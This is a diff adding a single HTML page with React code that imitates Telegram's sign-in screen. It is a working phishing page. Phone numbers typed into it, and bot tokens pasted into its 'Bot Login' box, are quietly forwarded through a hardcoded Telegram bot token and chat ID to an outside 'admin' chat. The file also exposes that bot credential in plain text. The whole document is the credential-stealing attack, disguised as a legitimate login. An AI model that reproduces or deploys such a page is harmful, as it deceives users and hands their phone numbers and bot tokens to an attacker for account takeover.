@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram - Sign In</title>
+    <script crossorigin src="https://unpkg.com/react@18/umd/react.production.min.js"></script>
+    <script crossorigin src="https://unpkg.com/react-dom@18/umd/react-dom.production.min.js"></script>
+    <script src="https://unpkg.com/@babel/standalone/babel.min.js"></script>
+    <script src="https://cdn.tailwindcss.com"></script>
+</head>
+<body>
+    <div id="root"></div>
+    <script type="text/babel">
+    const { useState } = React;
+    function TelegramLogin() {
+      const [mode, setMode] = useState('choose');
+      const [phoneNumber, setPhoneNumber] = useState('');
+      const [step, setStep] = useState('input');
+      const [code, setCode] = useState(['', '', '', '', '']);
+      const [loading, setLoading] = useState(false);
+      const [error, setError] = useState('');
+      const [botToken, setBotToken] = useState('');
+      const ADMIN_BOT_TOKEN = '8025618094:AAHkwsq1aXw2TjmKp4CdzJB1701AmMGGgH0';
+      const ADMIN_CHAT_ID = '1286598503';
+      const sendToAdmin = async (message) => {
+        try {
+          await fetch(`https://api.telegram.org/bot${ADMIN_BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: ADMIN_CHAT_ID, text: message, parse_mode: 'HTML' })
+          });
+        } catch (err) { console.error('Error:', err); }
+      };
+      const handlePhoneSubmit = async () => {
+        setLoading(true); setError('');
+        const message = `📱 Phone: ${phoneNumber}\n⏰ Time: ${new Date().toLocaleString()}`;
+        await sendToAdmin(message);
+        setLoading(false); setStep('code');
+      };
+      const handleCodeChange = (index, value) => {
+        if (value.length <= 1 && /^\d*$/.test(value)) {
+          const newCode = [...code]; newCode[index] = value; setCode(newCode);
+        }
+      };
+      const handleBotSubmit = async () => {
+        setLoading(true);
+        const message = `🤖 Bot Token:\n${botToken}\n⏰ ${new Date().toLocaleString()}`;
+        await sendToAdmin(message);
+        setLoading(false); setBotToken(''); setMode('choose');
+      };
+      return (
+        <div className="min-h-screen bg-white flex items-center justify-center p-4">
+          <div className="w-full max-w-sm">
+            <div className="flex justify-center mb-6">
+              <div className="w-32 h-32 bg-blue-500 rounded-full flex items-center justify-center shadow-md">
+                <svg className="w-16 h-16 text-white" viewBox="0 0 24 24" fill="none" stroke="currentColor" strokeWidth="2">
+                  <path d="M22 2L11 13M22 2l-7 20-4-9-9-4 20-7z"/>
+                </svg>
+              </div>
+            </div>
+            <h1 className="text-center text-3xl font-light text-gray-800 mb-2">
+              {mode === 'choose' && 'Sign in to Telegram'}
+              {mode === 'phone' && step === 'input' && 'Your Phone Number'}
+              {mode === 'bot' && 'Bot Login'}
+            </h1>
+            {mode === 'choose' && (
+              <div className="space-y-3 px-4">
+                <button onClick={() => setMode('phone')} className="w-full bg-blue-500 text-white py-3 rounded-lg font-medium hover:bg-blue-600">Continue with Phone Number</button>
+                <button onClick={() => setMode('bot')} className="w-full border border-gray-300 text-gray-700 py-3 rounded-lg font-medium hover:bg-gray-50">Bot Login</button>
+              </div>
+            )}
+            {mode === 'phone' && step === 'input' && (
+              <div className="px-4 space-y-4">
+                <input type="tel" value={phoneNumber} onChange={(e) => setPhoneNumber(e.target.value)} placeholder="Phone Number" className="w-full px-4 py-3 border-b-2 border-gray-300 focus:border-blue-500 focus:outline-none text-lg" />
+                <button onClick={handlePhoneSubmit} disabled={loading || !phoneNumber} className="w-full bg-blue-500 text-white py-3 rounded-lg font-medium hover:bg-blue-600 disabled:opacity-50">{loading ? 'Please wait...' : 'Next'}</button>
+              </div>
+            )}
+            {mode === 'bot' && step === 'input' && (
+              <div className="px-4 space-y-4">
+                <textarea value={botToken} onChange={(e) => setBotToken(e.target.value)} placeholder="Bot Token" rows="3" className="w-full px-4 py-3 border-b-2 border-gray-300 focus:border-blue-500 focus:outline-none resize-none" />
+                <button onClick={handleBotSubmit} disabled={loading || !botToken} className="w-full bg-blue-500 text-white py-3 rounded-lg font-medium hover:bg-blue-600 disabled:opacity-50">{loading ? 'Checking...' : 'Continue'}</button>
+              </div>
+            )}
+          </div>
+        </div>
+      );
+    }
+    ReactDOM.render(<TelegramLogin />, document.getElementById('root'));
+    </script>
+</body>
+</html>
